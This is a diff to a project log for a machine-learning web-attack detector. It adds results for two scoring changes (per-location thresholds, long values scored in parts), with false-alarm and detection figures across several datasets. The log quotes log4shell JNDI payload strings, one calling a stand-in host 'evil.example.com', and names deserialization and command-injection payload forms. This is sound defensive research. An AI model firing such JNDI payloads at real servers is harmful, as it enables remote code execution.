@@ -157,6 +157,46 @@ What B1 shows:
 - **Other test sets:** no measurable change.
 - **Recommendation (open for a decision):** take both fixes into the v4 base.
 
+### Steps B2 and B3: done (5 December 2026)
+
+Two changes of the scoring, with no training: a threshold for each location (B2) and long values
+scored in parts (B3). `scripts/scoring_runs.py` scored the 5 seed models of `b1-both` again (all
+variants, 17 minutes) and the 5 models of `seeds-v3` (B2 only, 7 minutes). Memory peak: 2.0 GB
+for the main process, plus about 0.2 GB for each of the 4 worker processes.
+The script also scores in the old way, and all 1,264 compared numbers are equal to the seed
+runs. Details and tables: [steps B2 and B3](model-results.md#steps-b2-and-b3-a-threshold-for-each-location-long-values-in-parts).
+Commands: [scoring runs](model-plan.md#scoring-runs-steps-b2-and-b3).
+
+How B2 shares the budget: with the one threshold, 16–35 distinct normal validation values are
+above it (option C, per seed). B2 allows the same number, and each location gets the same share
+of its own distinct values above its threshold (0.025–0.05%). Locations with fewer than 2,000
+distinct normal values take the threshold of all values together.
+
+What B2 and B3 show:
+
+- **B2 makes the false alarms much worse.** The normal validation headers have few distinct
+  values and low scores, so the header threshold falls far below the one threshold (−1.8 to 0.6
+  against 0.9 to 3.2). Then any header value that validation does not have is an alarm: ECML
+  false alarms 10.9% → 73.7% (`Cookie2: $Version="0"`–`"9"`), CSIC 0.02% → 80% (one old
+  User-Agent in all requests), SR-BH X-WAD 0.3% → 8.6%, all clear. The AUC falls on all sets.
+  The same with the `seeds-v3` models (ECML 11.1% → 92.0%) and with the method request.
+  Validation shows only +0.7 points of false alarms. **Recommendation: do not take it.**
+- **B3 does not fix ATRDF log4shell** (0.7% → 0.3% window, 0.6% split). The plan expected that
+  the payload alone scores high. But the ATRDF payloads have a long web address inside the
+  expression (`${jndi:ldaphttps://<site>/uploads/<hash>.exe}`), and the expression alone scores
+  −2.5 to 0.0 (median per seed), below the threshold. A short `${jndi:ldap://evil.example.com/a}`
+  scores 2.4–5.1. The training set has only 98 log4shell rows, mostly `fake.domain`, so the
+  fix belongs to the attack data (step B4). After B1 the same short payload scores 0.4–3.5
+  points lower than with v3 (mean 2.2), probably because the normal `http://` URLs made web
+  addresses look more normal.
+- **B3 costs detection with the v3 threshold method:** parts of long normal values score higher,
+  so the thresholds rise (seed 2026: 1.34 → 2.62 window, 2.45 split), and detection falls
+  (validation −1.2 / −0.9, ModSec-WP −9.2 / −8.0, both clear). At the same validation
+  false-alarm rate (method request), no change is measurable. Of the two methods, validation
+  chooses split (it loses less), but the difference is small. **Recommendation: do not take
+  it now.**
+- **v4 base: unchanged** by B2 and B3 (`b1-both` if the B1 fixes are taken).
+
 ## Fewer false alarms
 
 | Problem (v3) | Where | Fix |
@@ -164,13 +204,13 @@ What B1 shows:
 | `http://www.example.com` in a WordPress cookie scores 3.95. The URL values that v3 added are almost all `https://` | SR-BH: 383 of 400 sampled false alarms | Add normal `http://` URLs too, and URLs with paths and parameters. **Done (B1):** no more such false alarms |
 | `Cookie2: $Version="2"`: the `$`, `"` and `=` look like an injection | ECML: about 2.8 points of its 11.9%, in 3 of 5 seeds | Train with normal values of all standard headers, including the old cookie syntax (`$Version`, `$Path`). **Done (B1):** the `Cookie2` false alarms are gone with header values alone, but the ECML rate does not fall measurably |
 | The cookie `ckm-ctx-sf=%2F`: the feature "decoded 1 time" makes it suspect | Validation: 31 requests | Remove the decoding-pass feature. It did not help detection ("decoded 2 times" got a negative weight). Step A: without it, no measurable change |
-| One threshold for all locations | All sets | A threshold for each location (query, cookie, header, …), all set on validation |
+| One threshold for all locations | All sets | A threshold for each location (query, cookie, header, …), all set on validation. **Tried (B2): much worse.** The header threshold falls far below the others, and ECML and CSIC false alarms rise to 74–80% |
 
 ## Better detection
 
 | Problem (v3) | Where | Fix |
 |---|---|---|
-| log4shell inside a long URL: the many normal pieces of the URL outweigh the few attack pieces (the payload alone scores 4.55, inside the URL −3.42) | ATRDF log4shell: 1.7% | Score long values in parts (windows of about 100 characters, or split at `${`, `;` and `&`), and keep the highest part score |
+| log4shell inside a long URL: the many normal pieces of the URL outweigh the few attack pieces (the payload alone scores 4.55, inside the URL −3.42) | ATRDF log4shell: 1.7% (`b1-both`: 0.7%) | Score long values in parts (windows of about 100 characters, or split at `${`, `;` and `&`), and keep the highest part score. **Tried (B3): no effect.** The ATRDF expression itself has a long web address and scores low alone. Next: log4shell payloads with web addresses in the training data (B4) |
 | No deserialization attacks in training, so the decoded base64 text gets a low score (−2.45) | ATRDF cookie attacks | Add deserialization payloads from public lists: Java `rO0AB…`, PHP `O:8:"…"`, Python pickle |
 | cmdi is still weak | ModSec-WP cmdi: 53% | More kinds of cmdi in training (`;`, `\|`, `$( )` and backticks in different forms) |
 | A linear model scores each piece alone | All sets | Later: a non-linear model (gradient boosting, or a character CNN on the GPU) |
@@ -179,6 +219,7 @@ What B1 shows:
 
 1. Step 1: faster training, several seeds, one change at a time. Done, with step A.
 2. The cheap fixes with the largest expected effect: `http://` URLs and normal header values
-   (false alarms; done, step B1), long values in parts (log4shell), no decoding-pass feature.
-3. Deserialization and cmdi data.
+   (false alarms; done, step B1), a threshold for each location and long values in parts
+   (done, steps B2 and B3; recommendation: take neither), no decoding-pass feature.
+3. Attack data (step B4): deserialization, cmdi, and log4shell with web addresses.
 4. Later: a non-linear model.
